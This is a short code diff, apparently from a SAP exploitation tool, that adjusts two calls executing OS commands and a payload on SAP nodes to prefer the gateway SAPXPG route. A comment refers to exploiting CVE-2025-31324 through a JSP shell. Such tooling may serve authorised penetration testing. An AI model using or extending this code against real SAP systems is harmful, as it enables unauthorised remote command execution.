@@ -17377,12 +17377,14 @@ def create_app(api: SAPMAPApi) -> Bottle:
                         sapmap_exploit.execute_os_command(
                             node, step["command"], step["params"],
                             long_params=step.get("long_params"),
-                            soap_route=soap_route)
+                            soap_route=soap_route,
+                            prefer="gw_sapxpg")
                 _set_progress("Executing payload...")
                 result = sapmap_exploit.execute_os_command(
                     node, exec_cmd, exec_params,
                     long_params=exec_long,
-                    soap_route=soap_route)
+                    soap_route=soap_route,
+                    prefer="gw_sapxpg")
             elif method == "cve_31324":
                 # CVE-2025-31324 via the JSP shell has no 128/255-byte
                 # EXTPROG/PARAMS limits, so we skip the chunked base64 write
